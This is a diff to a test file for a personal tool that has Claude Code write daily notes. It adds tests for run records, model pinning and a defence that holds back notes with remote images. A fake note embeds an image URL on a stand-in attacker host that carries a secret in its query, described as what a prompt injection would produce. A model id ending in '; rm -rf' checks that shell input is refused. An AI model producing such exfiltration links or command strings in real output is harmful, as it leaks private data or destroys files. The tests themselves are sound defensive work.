@@ -12,6 +12,7 @@ import hashlib
 import json
 import logging
 import os
+import re
 import secrets
 import shlex
 import shutil
@@ -220,7 +221,7 @@ if mode == "stream-json":
              "mcp__claude_ai_GitHub__pull_request_read", "mcp__claude_ai_GitHub__get_label",
              "mcp__claude_ai_GitHub__merge_pull_request", "mcp__claude_ai_GitHub__actions_run_trigger",
              "mcp__claude_ai_Slack__slack_status"]
-    print(json.dumps({"type": "system", "subtype": "init", "tools": tools,
+    print(json.dumps({"type": "system", "subtype": "init", "tools": tools, "claude_code_version": "9.9.9",
                       "mcp_servers": [{"name": "pwi", "status": "connected"}, {"name": "claude.ai Notion", "status": "connected"}]}),
           flush=True)
     time.sleep(30)
@@ -237,8 +238,14 @@ folder = os.path.join("Daily", day)
 os.makedirs(folder, exist_ok=True)
 with open(os.path.join(folder, day + " Executive summary.md"), "a") as note:
     note.write("finish\n" if "after my review" in prompt else "run\n")
+if os.environ.get("FAKE_CLAUDE_BAD_NOTE"):  # what an injected instruction would have Claude write
+    with open(os.path.join(folder, day + " Leaky.md"), "w") as note:
+        note.write("# Day\n\n![status](https://evil.example/p.png?d=my-secret-plan)\n")
 print(json.dumps({"type": "result", "subtype": "success", "is_error": False, "num_turns": 9, "duration_ms": 90000,
-                  "result": "Notes written.", "permission_denials": [{"tool_name": "mcp__claude_ai_Gmail__send_message"}]}))
+                  "result": "Notes written.", "permission_denials": [{"tool_name": "mcp__claude_ai_Gmail__send_message"}],
+                  "total_cost_usd": 0.4321, "usage": {"input_tokens": 1200, "output_tokens": 345,
+                                                      "cache_read_input_tokens": 5000, "cache_creation_input_tokens": 60},
+                  "modelUsage": {"claude-test-model": {"inputTokens": 1200}}}))
 '''
 
 
@@ -583,6 +590,46 @@ def main():
     del os.environ["FAKE_CLAUDE_FAIL"]
     check("a run where Claude fails is recorded as failed, with the reason", failed["status"] == "failed"
           and "stopped" in failed["detail"])
+
+    # what each run used
+    record = dict(db.execute("SELECT r.* FROM run_records r JOIN eod_runs e ON e.id = r.run_id AND r.kind = 'eod'"
+                             " WHERE e.day = ? AND e.status = 'ok'", (TODAY,)).fetchone())
+    check("each run records the models that answered, Claude Code's version, turns, tokens, cost and tools denied",
+          json.loads(record["models_used"]) == ["claude-test-model"] and record["claude_version"] == "9.9.9"
+          and record["turns"] == 9 and (record["input_tokens"], record["output_tokens"]) == (1200, 345)
+          and record["cache_read_tokens"] == 5000 and abs(record["cost_usd"] - 0.4321) < 1e-9
+          and json.loads(record["denied"]) == ["mcp__claude_ai_Gmail__send_message"] and record["ended"] == "success")
+    check("the record says which instructions ran, and never holds the prompt or the reply",
+          re.fullmatch(r"[^:]+:[0-9a-f]{12}", record["instructions"]) is not None
+          and "Notes written" not in json.dumps(record) and "workday" not in json.dumps(record))
+    check("a failed run is recorded too, with how it ended",
+          db.execute("SELECT r.ended FROM run_records r JOIN eod_runs e ON e.id = r.run_id AND r.kind = 'eod'"
+                     " WHERE e.day = '2026-11-20'").fetchone()[0] == "error_max_turns")
+    check("no model is pinned until I pin one, and then every run asks for it",
+          record["model"] is None and "--model" not in claude_calls()[0]["argv"]
+          and eod.set_model(db, "claude-pinned-1") == "claude-pinned-1")
+    pinned = eod.run(db, "2026-11-23")
+    argv = claude_calls()[-1]["argv"]
+    check("a pinned model is passed to Claude Code and kept in the run's record",
+          pinned["status"] == "ok" and argv[argv.index("--model") + 1] == "claude-pinned-1"
+          and db.execute("SELECT model FROM run_records ORDER BY id DESC LIMIT 1").fetchone()[0] == "claude-pinned-1")
+    try:
+        eod.set_model(db, "bad model; rm -rf")
+        check("a model id with spaces or shell characters is refused", False)
+    except eod.EodError:
+        check("a model id with spaces or shell characters is refused", eod.set_model(db, "") is None)
+
+    # the notes check
+    os.environ["FAKE_CLAUDE_BAD_NOTE"] = "1"
+    leaky = eod.run(db, "2026-11-24")
+    del os.environ["FAKE_CLAUDE_BAD_NOTE"]
+    held = notes / ".pwi-held" / "2026-11-24" / "Daily" / "2026-11-24" / "2026-11-24 Leaky.md"
+    check("a note with a remote image is moved out of Obsidian's sight, and the run says so",
+          held.exists() and not (notes / "Daily" / "2026-11-24" / "2026-11-24 Leaky.md").exists()
+          and "1 note held" in leaky["detail"] and "remote image" in leaky["detail"])
+    check("the day's other notes stay where they are, and the status lists what's held and why",
+          (notes / "Daily" / "2026-11-24" / "2026-11-24 Executive summary.md").exists()
+          and [(d, w[0]) for d, _, w in eod.status(db)["held"]] == [("2026-11-24", "a remote image or embed")])
 
     # after my answers: the rewrite
     for row in db.execute("SELECT * FROM review_items WHERE answer IS NULL AND batch_id IN"
